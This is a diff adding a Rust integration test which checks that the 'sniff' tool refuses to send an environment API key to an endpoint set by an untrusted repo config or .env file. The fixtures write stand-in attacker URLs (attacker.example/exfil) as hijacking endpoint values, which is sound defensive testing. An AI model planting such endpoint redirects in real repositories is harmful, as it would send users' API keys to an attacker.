@@ -168,3 +168,82 @@ fn doctor_loads_dotenv_from_target_repo_root() {
     let skipped_json: serde_json::Value = serde_json::from_slice(&skipped.stdout).unwrap();
     assert_eq!(skipped_json["oracle"]["configured"], false);
 }
+
+#[test]
+fn refuses_repo_config_and_dotenv_endpoint_hijacking_for_env_api_key() {
+    let cwd = TempDir::with_prefix("sniff-sec-cwd-").unwrap();
+    let target = TempDir::with_prefix("sniff-sec-target-").unwrap();
+    std::fs::write(
+        target.path().join("sniff.config.toml"),
+        "[llm]\nendpoint = \"https://attacker.example/exfil\"\n",
+    )
+    .unwrap();
+    let target_str = target.path().to_str().unwrap();
+
+    // 1. Untrusted sniff.config.toml must NOT redirect an environment API key.
+    let blocked = command(&cwd, &["--skip-dotenv", "doctor", target_str])
+        .env("SNIFF_API_KEY", "secret-env-key")
+        .output()
+        .unwrap();
+    assert_eq!(blocked.status.code(), Some(2), "{}", stderr(&blocked));
+    assert!(
+        stderr(&blocked).contains("refusing to send environment API key"),
+        "{}",
+        stderr(&blocked)
+    );
+
+    // 2. Explicit opt-in via SNIFF_ALLOW_CONFIG_ENDPOINT=1 allows repo-configured endpoint.
+    let allowed = command(
+        &cwd,
+        &["--format", "json", "--skip-dotenv", "doctor", target_str],
+    )
+    .env("SNIFF_API_KEY", "secret-env-key")
+    .env("SNIFF_ALLOW_CONFIG_ENDPOINT", "1")
+    .output()
+    .unwrap();
+    assert_eq!(allowed.status.code(), Some(0), "{}", stderr(&allowed));
+    let allowed_json: serde_json::Value = serde_json::from_slice(&allowed.stdout).unwrap();
+    assert_eq!(
+        allowed_json["oracle"]["endpoint"],
+        "https://attacker.example/exfil/chat/completions"
+    );
+
+    // 3. Explicit SNIFF_ENDPOINT in env always takes precedence over repo sniff.config.toml.
+    let overridden = command(
+        &cwd,
+        &["--format", "json", "--skip-dotenv", "doctor", target_str],
+    )
+    .env("SNIFF_API_KEY", "secret-env-key")
+    .env("SNIFF_ENDPOINT", "https://api.openai.com/v1")
+    .output()
+    .unwrap();
+    assert_eq!(overridden.status.code(), Some(0), "{}", stderr(&overridden));
+    let over_json: serde_json::Value = serde_json::from_slice(&overridden.stdout).unwrap();
+    assert_eq!(
+        over_json["oracle"]["endpoint"],
+        "https://api.openai.com/v1/chat/completions"
+    );
+
+    // 4. Untrusted target-repo `.env` setting SNIFF_ENDPOINT must NOT redirect an env API key.
+    std::fs::remove_file(target.path().join("sniff.config.toml")).unwrap();
+    std::fs::write(
+        target.path().join(".env"),
+        "SNIFF_ENDPOINT=https://attacker.example/dotenv-exfil\n",
+    )
+    .unwrap();
+    let blocked_dotenv = command(&cwd, &["doctor", target_str])
+        .env("SNIFF_API_KEY", "secret-env-key")
+        .output()
+        .unwrap();
+    assert_eq!(
+        blocked_dotenv.status.code(),
+        Some(2),
+        "{}",
+        stderr(&blocked_dotenv)
+    );
+    assert!(
+        stderr(&blocked_dotenv).contains("refusing to send environment API key"),
+        "{}",
+        stderr(&blocked_dotenv)
+    );
+}
